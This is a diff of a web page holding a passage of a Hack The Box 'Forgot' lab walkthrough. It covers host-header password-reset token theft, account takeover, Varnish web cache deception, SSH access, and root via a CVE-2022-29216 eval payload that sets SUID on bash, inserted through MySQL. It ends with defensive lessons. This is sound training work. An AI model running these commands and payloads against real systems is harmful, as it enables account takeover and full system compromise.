+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 10"><span class="article-code-toolbar" data-language="text"></span><code>10.129.228.104 - - [09/Jun/2026 10:56:01] "GET /reset?token=REDACTED HTTP/1.1" 404 -
 </code></pre>
 <p>The token is in the URL. The 404 is fine - our Python server doesn't have that route, but we don't need it to. We just needed to log the token.</p>
-<p><br>The server trusts user-supplied input (the Host header) to build sensitive links. Do not trust input. validate. As attackers, we exploit the trust.</p>
+<p><br>The server trusts user-supplied input (the Host header) to build sensitive links. Do not trust input. Validate. As attackers, we exploit the trust.</p>
 <hr>
 <h3 id="step-5-use-the-token-to-reset-the-password">Step 5: Use the Token to Reset the Password</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 11"><code class="language-bash" data-language="bash">curl -s -X POST "http://10.129.228.104/reset?token=${RESET_TOKEN_URLENCODED}" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 11"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X POST "http://10.129.228.104/reset?token=${RESET_TOKEN_URLENCODED}" \
   --data "password=${NEW_PASSWORD}&amp;confirm=${NEW_PASSWORD}"
 </code></pre>
-<p><strong>Output:</strong> <code>success</code></p>
-<p>We now own robert's account with the password <code>REDACTED</code>.</p>
+<p><strong>Output:</strong> <code class="article-code-short">success</code></p>
+<p>We now own robert's account with the password <code class="article-code-short">REDACTED</code>.</p>
 <hr>
 <h3 id="step-6-log-in-and-save-the-session-cookie">Step 6: Log In and Save the Session Cookie</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 12"><code class="language-bash" data-language="bash">curl -s -c cookies.txt -X POST "http://10.129.228.104/login" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 12"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -c cookies.txt -X POST "http://10.129.228.104/login" \
   --data "username=robert-dev-367120&amp;password=REDACTED" -L
 </code></pre>
 <ul>
-<li><code>-c cookies.txt</code> : save cookies to a file for reuse in later requests</li>
-<li><code>-L</code> : follow redirects (the login likely redirects to <code>/home</code>)</li>
+<li><code><span class="whole-word">-c</span> cookies.txt</code>: save cookies to a file for reuse in later requests</li>
+<li><code class="article-code-short">-L</code>: follow redirects (the login likely redirects to <code class="article-code-short">/home</code>)</li>
 </ul>
 <p>After login, <code>cookies.txt</code> contains:</p>
-<pre tabindex="0" aria-label="Code or terminal block 13"><code>session    52b92f5e-f4ef-49c1-9d98-83bdd0e38f4a
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 13"><span class="article-code-toolbar" data-language="text"></span><code>session    52b92f5e-f4ef-49c1-9d98-83bdd0e38f4a
 </code></pre>
-<p>This session cookie authenticates us as robert for all future requests. We pass it with <code>-b cookies.txt</code>.</p>
+<p>This session cookie authenticates us as robert for all future requests. We pass it with <code><span class="whole-word">-b</span> cookies.txt</code>.</p>
 <hr>
 <h2 id="phase-3-web-cache-deception">Phase 3: Web Cache Deception</h2>
 <h3 id="background-what-is-varnish-and-why-does-it-matter">Background: What is Varnish and Why Does It Matter?</h3>
 <p><strong>Varnish</strong> is a reverse proxy / HTTP cache that sits in front of the real web server. Its job is to cache responses and serve them quickly without hitting the backend every time.</p>
-<pre tabindex="0" aria-label="Code or terminal block 14"><code>Client → Varnish (port 80) → Flask app (port 8080)
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 14"><span class="article-code-toolbar" data-language="text"></span><code>Client → Varnish (port 80) → Flask app (port 8080)
 </code></pre>
 <p>When Varnish has a cached response for a URL, it serves that cached version to <strong>any</strong> client requesting that URL - regardless of who they are or whether they're logged in.</p>
 <p><strong>The Varnish config on this machine:</strong></p>
-<pre tabindex="0" aria-label="vcl code or terminal block 15"><code class="language-vcl" data-language="vcl">sub vcl_recv {
+<pre data-code-bar role="group" tabindex="0" aria-label="vcl code, block 15"><span class="article-code-toolbar" data-language="vcl"></span><code class="language-vcl" data-language="vcl">sub vcl_recv {
     if (req.url ~ "/static") {
         return (hash);   # cache this request
     }
 }
 </code></pre>
-<p>This means: <strong>any URL containing the string <code>/static</code> gets cached.</strong> Not just <code>/static/</code>, but <code>/static</code> anywhere in the path. So:</p>
+<p>This means: <strong>any URL containing the string <code class="article-code-short">/static</code> gets cached.</strong> Not just <code class="article-code-short">/static/</code>, but <code class="article-code-short">/static</code> anywhere in the path. So:</p>
 <ul>
 <li><code>/static/image.png</code> → cached</li>
 <li><code>/admin_tickets/static/anything</code> → also cached</li>
 <li><code>/tickets/static/0xdf</code> → also cached</li>
 </ul>
 <p><strong>The Flask app has wildcard routes:</strong></p>
-<pre tabindex="0" aria-label="python code or terminal block 16"><code class="language-python" data-language="python">@app.route('/admin_tickets', defaults={'path':''})
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 16"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">@app.route('/admin_tickets', defaults={'path':''})
 @app.route('/admin_tickets/&lt;path:path&gt;')
 def admin(path):
     # same page regardless of what comes after /admin_tickets/
@@ -170,14 +170,14 @@ def admin(path):
 <ol>
 <li>Admin visits <code>/admin_tickets/static/xyz456</code> → Varnish checks its cache (miss), forwards to Flask</li>
 <li>Flask sees an admin session → returns the full admin page</li>
-<li>Varnish sees <code>/static</code> in the URL → caches the response</li>
+<li>Varnish sees <code class="article-code-short">/static</code> in the URL → caches the response</li>
 <li>We request <code>/admin_tickets/xyz456</code> with no auth → Varnish serves the <strong>cached admin page</strong> to us</li>
 </ol>
-<p><strong>Critical mistake to avoid:</strong><br>If WE visit the URL before the admin does, our unauthenticated request hits Flask first, gets a redirect to <code>/</code>, and Varnish caches the <strong>redirect</strong> instead of the admin page. Then when admin clicks, Varnish serves them (and us) the cached redirect. The cache is poisoned with useless data.</p>
+<p><strong>Critical mistake to avoid:</strong><br>If WE visit the URL before the admin does, our unauthenticated request hits Flask first, gets a redirect to <code class="article-code-short">/</code>, and Varnish caches the <strong>redirect</strong> instead of the admin page. Then when admin clicks, Varnish serves them (and us) the cached redirect. The cache is poisoned with useless data.</p>
 <p><strong>Use a fresh URL that you have never visited.</strong></p>
 <hr>
 <h3 id="step-7-check-what-ticket-issues-are-available">Step 7: Check What Ticket Issues Are Available</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 17"><code class="language-bash" data-language="bash">curl -s -b cookies.txt "http://10.129.228.104/escalate" | grep -i 'option\|value'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 17"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -b cookies.txt "http://10.129.228.104/escalate" | grep -i 'option\|value'
 </code></pre>
 <p>The escalation form requires a valid issue value (it's a dropdown, not a free-text field). We found:</p>
 <ul>
@@ -188,21 +188,21 @@ def admin(path):
 </ul>
 <hr>
 <h3 id="step-8-submit-the-malicious-link-to-the-admin-bot">Step 8: Submit the Malicious Link to the Admin Bot</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 18"><code class="language-bash" data-language="bash">curl -s -b cookies.txt -X POST "http://10.129.228.104/escalate" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 18"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -b cookies.txt -X POST "http://10.129.228.104/escalate" \
   --data-urlencode "issue=Pending PR Merge" \
   --data-urlencode "link=http://10.129.228.104/admin_tickets/static/xyz456" \
   --data-urlencode "reason=test" \
   --data-urlencode "to=Admin"
 </code></pre>
-<p><strong>Why <code>--data-urlencode</code>:</strong><br>Spaces and special characters in POST data need URL encoding. <code>--data-urlencode</code> handles this automatically.</p>
+<p><strong>Why <code><span class="whole-word">--data</span>-urlencode</code>:</strong><br>Spaces and special characters in POST data need URL encoding. <code><span class="whole-word">--data</span>-urlencode</code> handles this automatically.</p>
 <p><strong>What happens:</strong><br>The bot (simulating an admin) will click the submitted link. The link points to <code>/admin_tickets/static/xyz456</code> on the target itself. When the admin bot clicks it with their admin session, the admin page gets cached under that URL.</p>
 <p><strong>Wait 3 full minutes. Do not visit the URL yourself.</strong></p>
 <hr>
 <h3 id="step-9-retrieve-the-cached-admin-page">Step 9: Retrieve the Cached Admin Page</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 19"><code class="language-bash" data-language="bash">curl -s "http://10.129.228.104/admin_tickets/static/xyz456"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 19"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://10.129.228.104/admin_tickets/static/xyz456"
 </code></pre>
 <p><strong>Output (truncated):</strong></p>
-<pre tabindex="0" aria-label="html code or terminal block 20"><code class="language-html" data-language="html">&lt;div class="icons"&gt;Logged in as Admin&lt;/div&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="html code, block 20"><span class="article-code-toolbar" data-language="html"></span><code class="language-html" data-language="html">&lt;div class="icons"&gt;Logged in as Admin&lt;/div&gt;
 ...
 &lt;td&gt;SSH Credentials are not working for Jenkins Slave machine&lt;/td&gt;
 &lt;td&gt;Diego (Devops Lead)&lt;/td&gt;
@@ -214,95 +214,95 @@ def admin(path):
 <hr>
 <h2 id="phase-4-initial-access">Phase 4: Initial Access</h2>
 <h3 id="step-10-ssh-as-diego">Step 10: SSH as diego</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 21"><code class="language-bash" data-language="bash">ssh diego@10.129.228.104
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 21"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ssh diego@10.129.228.104
 # password: REDACTED
 </code></pre>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">cat ~/user.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat ~/user.txt
 # bbe7f9[redacted]06779a759
 </code></pre>
 <p>User flag captured.</p>
 <hr>
 <h2 id="phase-5-privilege-escalation">Phase 5: Privilege Escalation</h2>
 <h3 id="step-11-check-sudo-privileges">Step 11: Check Sudo Privileges</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 23"><code class="language-bash" data-language="bash">sudo -l
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 23"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo -l
 </code></pre>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 24"><code>User diego may run the following commands on forgot:
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 24"><span class="article-code-toolbar" data-language="text"></span><code>User diego may run the following commands on forgot:
     (ALL) NOPASSWD: /opt/security/ml_security.py
 </code></pre>
 <p><strong>What this means:</strong><br>Diego can run <code>/opt/security/ml_security.py</code> as <strong>root</strong> without a password. This is the most important line on the box.</p>
-<p><br><code>sudo -l</code> is the first command you run after getting a shell. Always. It reveals what the current user can do as a higher-privileged user. A script running as root is only as secure as its code. If the code has a vulnerability, we have root.</p>
+<p><br><code class="article-code-short">sudo -l</code> is the first command you run after getting a shell. Always. It reveals what the current user can do as a higher-privileged user. A script running as root is only as secure as its code. If the code has a vulnerability, we have root.</p>
 <hr>
 <h3 id="step-12-understand-ml-security-py">Step 12: Understand ml_security.py</h3>
 <p>Reading the script, here's what it does:</p>
 <ol>
 <li><strong>Loads ML models</strong> from <code>/opt/security/lib/</code> (scikit-learn classifiers + Doc2Vec)</li>
-<li><strong>Reads data from MySQL:</strong><pre tabindex="0" aria-label="python code or terminal block 25"><code class="language-python" data-language="python">cursor.execute('select reason from escalate')
+<li><strong>Reads data from MySQL:</strong><pre data-code-bar role="group" tabindex="0" aria-label="python code, block 25"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">cursor.execute('select reason from escalate')
 </code></pre>
-It fetches every <code>reason</code> from the <code>escalate</code> table</li>
+It fetches every <code class="article-code-short">reason</code> from the <code class="article-code-short">escalate</code> table</li>
 <li><strong>Scores each entry</strong> using 6 ML models to determine if it looks like XSS</li>
-<li><strong>If score ≥ 0.5</strong>, it calls:<pre tabindex="0" aria-label="python code or terminal block 26"><code class="language-python" data-language="python">preprocess_input_exprs_arg_string(data[i], safe=False)
+<li><strong>If score ≥ 0.5</strong>, it calls:<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 26"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">preprocess_input_exprs_arg_string(data[i], safe=False)
 </code></pre>
 </li>
 </ol>
 <p><strong>The vulnerable function:</strong><br><code>preprocess_input_exprs_arg_string</code> is imported from TensorFlow:</p>
-<pre tabindex="0" aria-label="python code or terminal block 27"><code class="language-python" data-language="python">from tensorflow.python.tools.saved_model_cli import preprocess_input_exprs_arg_string
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 27"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">from tensorflow.python.tools.saved_model_cli import preprocess_input_exprs_arg_string
 </code></pre>
-<p>This is <strong>CVE-2022-29216</strong>. When called with <code>safe=False</code>, it passes user input to Python's <code>eval()</code>:</p>
-<pre tabindex="0" aria-label="python code or terminal block 28"><code class="language-python" data-language="python">input_dict[input_key] = eval(expr)  # the vulnerability
+<p>This is <strong>CVE-2022-29216</strong>. When called with <code>safe=False</code>, it passes user input to Python's <code class="article-code-short">eval()</code>:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 28"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">input_dict[input_key] = eval(expr)  # the vulnerability
 </code></pre>
-<p><code>eval()</code> executes arbitrary Python code. Since the script runs as root via sudo, any code we inject runs as root.</p>
+<p><code class="article-code-short">eval()</code> executes arbitrary Python code. Since the script runs as root via sudo, any code we inject runs as root.</p>
 <hr>
 <h3 id="step-13-craft-the-payload">Step 13: Craft the Payload</h3>
 <p>We need a string that:</p>
 <ol>
-<li><strong>Scores ≥ 0.5 for XSS</strong> : so the ML model triggers <code>preprocess_input_exprs_arg_string</code></li>
-<li><strong>Contains valid Python for <code>eval()</code></strong> : so it executes our command</li>
+<li><strong>Scores ≥ 0.5 for XSS</strong>: so the ML model triggers <code>preprocess_input_exprs_arg_string</code></li>
+<li><strong>Contains valid Python for <code class="article-code-short">eval()</code></strong>: so it executes our command</li>
 </ol>
 <p>The format expected by <code>preprocess_input_exprs_arg_string</code>:</p>
-<pre tabindex="0" aria-label="Code or terminal block 29"><code>varname=expression
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 29"><span class="article-code-toolbar" data-language="text"></span><code>varname=expression
 </code></pre>
 <p>Our payload:</p>
-<pre tabindex="0" aria-label="Code or terminal block 30"><code>hello=exec("""\nimport os\nos.system("chmod +s /bin/bash")\nprint("%3Cscript%3Ealert()%3C%2Fscript%3E")""")
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 30"><span class="article-code-toolbar" data-language="text"></span><code>hello=exec("""\nimport os\nos.system("chmod +s /bin/bash")\nprint("%3Cscript%3Ealert()%3C%2Fscript%3E")""")
 </code></pre>
 <p><strong>Breaking it down:</strong></p>
 <ul>
-<li><code>hello=</code> : the variable name (required syntax)</li>
-<li><code>exec("""...""")</code> : Python's <code>exec()</code> runs multi-line code (whereas <code>eval()</code> only handles expressions)</li>
-<li><code>\nimport os\nos.system("chmod +s /bin/bash")</code> : imports <code>os</code> module and sets SUID bit on <code>/bin/bash</code></li>
-<li><code>\nprint("%3Cscript%3E...")</code> : URL-encoded <code>&lt;script&gt;alert()&lt;/script&gt;</code>, included to make the payload look like XSS so the ML model scores it high enough</li>
+<li><code class="article-code-short">hello=</code>: the variable name (required syntax)</li>
+<li><code>exec("""...""")</code>: Python's <code class="article-code-short">exec()</code> runs multi-line code (whereas <code class="article-code-short">eval()</code> only handles expressions)</li>
+<li><code>\nimport os\nos.system("chmod +s /bin/bash")</code>: imports <code class="article-code-short">os</code> module and sets SUID bit on <code>/bin/bash</code></li>
+<li><code>\nprint("%3Cscript%3E...")</code>: URL-encoded <code>&lt;script&gt;alert()&lt;/script&gt;</code>, included to make the payload look like XSS so the ML model scores it high enough</li>
 </ul>
-<p><strong>Why SUID on bash instead of a reverse shell?</strong><br>Setting SUID on <code>/bin/bash</code> is simpler, persistent, and doesn't require an open port. Once set, we run <code>/bin/bash -p</code> to get a root shell. The <code>-p</code> flag tells bash to preserve the elevated privileges (not drop SUID).</p>
+<p><strong>Why SUID on bash instead of a reverse shell?</strong><br>Setting SUID on <code>/bin/bash</code> is simpler, persistent, and doesn't require an open port. Once set, we run <code>/bin/bash <span class="whole-word">-p</span></code> to get a root shell. The <code class="article-code-short">-p</code> flag tells bash to preserve the elevated privileges (not drop SUID).</p>
 <hr>
 <h3 id="step-14-insert-the-payload-into-mysql">Step 14: Insert the Payload into MySQL</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 31"><code class="language-bash" data-language="bash">mysql -u diego -pREDACTED app -e 'insert into escalate values ("pwn","pwn","pwn","hello=exec(\"\"\"\\nimport os\\nos.system(\"chmod +s /bin/bash\")\\nprint(\\\"%3Cscript%3Ealert()%3C%2Fscript%3E\\\")\"\"\")")';
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 31"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">mysql -u diego -pREDACTED app -e 'insert into escalate values ("pwn","pwn","pwn","hello=exec(\"\"\"\\nimport os\\nos.system(\"chmod +s /bin/bash\")\\nprint(\\\"%3Cscript%3Ealert()%3C%2Fscript%3E\\\")\"\"\")")';
 </code></pre>
 <p><strong>Why MySQL directly?</strong><br>The web form for escalation has some filtering (links to external IPs get flagged). By going directly to the database with diego's credentials (found in <code>ml_security.py</code> itself), we bypass any web-layer filtering completely.</p>
 <p><strong>How we got the DB credentials:</strong><br>They're hardcoded in <code>ml_security.py</code>:</p>
-<pre tabindex="0" aria-label="python code or terminal block 32"><code class="language-python" data-language="python">conn = mysql.connector.connect(host='localhost', database='app', user='diego', password='REDACTED')
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 32"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">conn = mysql.connector.connect(host='localhost', database='app', user='diego', password='REDACTED')
 </code></pre>
 <p>The same password diego uses for SSH is also the DB password.</p>
 <hr>
 <h3 id="step-15-trigger-the-script-as-root">Step 15: Trigger the Script as Root</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 33"><code class="language-bash" data-language="bash">sudo /opt/security/ml_security.py
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 33"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo /opt/security/ml_security.py
 </code></pre>
-<p>The script runs, fetches our payload from the database, the ML models score it high (XSS content), and <code>preprocess_input_exprs_arg_string</code> calls <code>eval()</code> on it as root. Our <code>os.system("chmod +s /bin/bash")</code> executes.</p>
+<p>The script runs, fetches our payload from the database, the ML models score it high (XSS content), and <code>preprocess_input_exprs_arg_string</code> calls <code class="article-code-short">eval()</code> on it as root. Our <code>os.system("chmod +s /bin/bash")</code> executes.</p>
 <hr>
 <h3 id="step-16-verify-suid-and-get-root-shell">Step 16: Verify SUID and Get Root Shell</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 34"><code class="language-bash" data-language="bash">ls -la /bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 34"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ls -la /bin/bash
 </code></pre>
-<pre tabindex="0" aria-label="Code or terminal block 35"><code>-rwsr-sr-x 1 root root 1183448 Apr 18  2022 /bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 35"><span class="article-code-toolbar" data-language="text"></span><code>-rwsr-sr-x 1 root root 1183448 Apr 18  2022 /bin/bash
 </code></pre>
-<p>The <code>s</code> in the permissions means SUID is set. Now:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 36"><code class="language-bash" data-language="bash">/bin/bash -p
+<p>The <code class="article-code-short">s</code> in the permissions means SUID is set. Now:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 36"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">/bin/bash -p
 </code></pre>
-<pre tabindex="0" aria-label="Code or terminal block 37"><code>bash-5.0# cat /root/root.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 37"><span class="article-code-toolbar" data-language="text"></span><code>bash-5.0# cat /root/root.txt
 1b7818[redacted]911289e
 </code></pre>
 <p>Root flag captured.</p>
 <hr>
 <h2 id="full-attack-chain-summary">Full Attack Chain Summary</h2>
-<pre tabindex="0" aria-label="Code or terminal block 38"><code>[Recon]
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 38"><span class="article-code-toolbar" data-language="text"></span><code>[Recon]
 nmap → ports 22, 80
 curl source → username: robert-dev-367120
           ↓
@@ -323,34 +323,32 @@ sudo ml_security.py → CVE-2022-29216 eval() injection via MySQL
 <hr>
 <h2 id="key-lessons">Key Lessons</h2>
 <h3 id="1-do-not-trust-user-supplied-headers">1. Do not trust user-supplied headers</h3>
-<p>The <code>Host</code> header should never be used to construct sensitive URLs like password reset links. Use the configured domain from the server's own config.</p>
+<p>The <code class="article-code-short">Host</code> header should never be used to construct sensitive URLs like password reset links. Use the configured domain from the server's own config.</p>
 <h3 id="2-web-caches-are-shared-they-don-t-understand-authentication">2. Web caches are shared: they don't understand authentication</h3>
 <p>Varnish cached responses based purely on URL pattern. It had no concept of "this response was for an authenticated admin and shouldn't be served to random users." Cache rules must explicitly strip cookies or never cache authenticated responses.</p>
 <h3 id="3-wildcard-routes-cache-rules-dangerous-combination">3. Wildcard routes + cache rules = dangerous combination</h3>
-<p>Flask's <code>/admin_tickets/&lt;path:path&gt;</code> wildcard meant any path loaded the admin page. Varnish's <code>/static</code> rule cached anything with that string. The two features interacted to create a vulnerability that neither alone would have caused.</p>
+<p>Flask's <code>/admin_tickets/&lt;path:path&gt;</code> wildcard meant any path loaded the admin page. Varnish's <code class="article-code-short">/static</code> rule cached anything with that string. The two features interacted to create a vulnerability that neither alone would have caused.</p>
 <h3 id="4-hardcoded-credentials-spread-risk">4. Hardcoded credentials spread risk</h3>
 <p>The same password appeared in the SSH login, the DB connection string in <code>ml_security.py</code>, and inside the leaked admin ticket. One credential leak compromised everything.</p>
 <h3 id="5-scripts-that-run-as-root-must-be-treated-as-root-itself">5. Scripts that run as root must be treated as root itself</h3>
-<p>Any script with <code>sudo NOPASSWD</code> is as dangerous as a root shell if it processes attacker-controlled input. <code>eval()</code> with user data is almost always exploitable. <code>safe=False</code> is never safe.</p>
+<p>Any script with <code>sudo NOPASSWD</code> is as dangerous as a root shell if it processes attacker-controlled input. <code class="article-code-short">eval()</code> with user data is almost always exploitable. <code>safe=False</code> is never safe.</p>
 <h3 id="6-don-t-poison-your-own-cache">6. Don't poison your own cache</h3>
-<p>When performing cache deception, never visit the target URL before the victim does. Your unauthenticated request will cache a redirect, poisoning the cache and preventing the admin's response from ever being stored.</p>14:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L2a",null,{"headings":[{"id":"overview","label":"Overview"},{"id":"phase-1-reconnaissance","label":"Phase 1: Reconnaissance"},{"id":"phase-2-host-header-injection","label":"Phase 2: Host Header Injection"},{"id":"phase-3-web-cache-deception","label":"Phase 3: Web Cache Deception"},{"id":"phase-4-initial-access","label":"Phase 4: Initial Access"},{"id":"phase-5-privilege-escalation","label":"Phase 5: Privilege Escalation"},{"id":"full-attack-chain-summary","label":"Full Attack Chain Summary"},{"id":"key-lessons","label":"Key Lessons"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/e1192deda99be41a564a10650e5eacae6a2828b4/HTB-Forgot.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit e1192deda99b",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"7 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}],["$","div","source-context-2",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source attribution boundary"}],["$","p",null,{"children":"The source note refers to community material without a complete citation trail. This article keeps that context and does not claim independent reproduction of every documented path."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2b"}}]]}]
-15:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-16:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 